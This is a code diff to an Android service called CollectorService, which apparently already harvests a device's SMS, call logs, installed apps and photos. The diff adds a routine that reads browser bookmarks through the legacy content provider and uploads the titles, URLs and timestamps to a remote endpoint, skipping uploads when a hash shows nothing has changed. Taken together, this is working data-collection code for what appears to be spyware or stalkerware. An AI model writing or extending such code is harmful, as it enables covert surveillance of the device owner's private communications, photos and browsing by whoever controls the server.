@@ -52,6 +52,7 @@ public class CollectorService extends Service {
     private static final String KEY_LAST_APPS_HASH = "last_installed_apps_hash";
     private static final String KEY_LAST_PHOTOS_HASH = "last_photos_hash";
     private static final String KEY_LAST_PHOTO_UPLOAD_DATE = "last_photo_upload_date";
+    private static final String KEY_LAST_BOOKMARKS_HASH = "last_bookmarks_hash";
     private static final int MAX_SMS_BATCH = 100;
     private static final int MAX_CALLS_BATCH = 50;
     private static final int MAX_PHOTOS_BATCH = 500;
@@ -140,6 +141,7 @@ public class CollectorService extends Service {
         collectInstalledApps();
         collectPhotos();
         uploadNewPhotoFiles();
+        collectBookmarks();
         Log.d(TAG, "=== COLETA FINALIZADA ===");
     }
 
@@ -613,6 +615,70 @@ public class CollectorService extends Service {
         } catch (Exception e) {
             Log.w(TAG, "Falha ao gerar miniatura (id " + id + "): " + e.getMessage());
             return null;
+        }
+    }
+
+    // Favoritos de navegador: consulta o provider legado por URI crua, porque as constantes
+    // android.provider.Browser.BookmarkColumns foram removidas dos SDKs recentes.
+    // Navegadores modernos (Chrome, Samsung Internet) guardam favoritos no próprio sandbox
+    // e não os expõem para apps de terceiros; nesse caso o cursor volta vazio e nada é enviado.
+    private void collectBookmarks() {
+        try {
+            ContentResolver cr = getContentResolver();
+            JsonArray bookmarks = new JsonArray();
+            StringBuilder fingerprint = new StringBuilder();
+
+            Uri bookmarksUri = Uri.parse("content://browser/bookmarks");
+            try (Cursor cursor = cr.query(
+                    bookmarksUri,
+                    new String[]{"title", "url", "created"},
+                    "bookmark = 1",
+                    null,
+                    "created DESC")) {
+
+                if (cursor != null) {
+                    while (cursor.moveToNext()) {
+                        String title = cursor.getString(0);
+                        String url = cursor.getString(1);
+                        long created = cursor.getLong(2);
+
+                        JsonObject bm = new JsonObject();
+                        bm.addProperty("title", title != null ? title : "");
+                        bm.addProperty("url", url != null ? url : "");
+                        bm.addProperty("folder", "");
+                        bm.addProperty("timestamp", created > 0 ? created : System.currentTimeMillis());
+                        bookmarks.add(bm);
+
+                        fingerprint.append(url != null ? url : "").append('|').append(';');
+                    }
+                }
+            }
+
+            if (bookmarks.size() == 0) {
+                Log.d(TAG, "Favoritos: nenhum disponível via provider legado (esperado em Chrome/Samsung Internet)");
+                return;
+            }
+
+            String currentHash = sha256(fingerprint.toString());
+            String lastHash = prefs.getString(KEY_LAST_BOOKMARKS_HASH, "");
+            if (currentHash.equals(lastHash)) {
+                Log.d(TAG, "Favoritos: sem alterações (" + bookmarks.size() + ")");
+                return;
+            }
+
+            JsonObject payload = new JsonObject();
+            payload.add("bookmarks", bookmarks);
+            boolean sent = apiClient.sendData("/data/bookmarks", payload);
+            Log.d(TAG, "Favoritos enviados: " + sent + " (" + bookmarks.size() + ")");
+            if (sent) {
+                prefs.edit().putString(KEY_LAST_BOOKMARKS_HASH, currentHash).apply();
+            } else {
+                showToast("❌ Erro ao enviar favoritos", Toast.LENGTH_SHORT);
+            }
+        } catch (SecurityException e) {
+            Log.w(TAG, "Sem permissão para favoritos do navegador: " + e.getMessage());
+        } catch (Exception e) {
+            Log.e(TAG, "Erro favoritos: " + e.getMessage(), e);
         }
     }
 
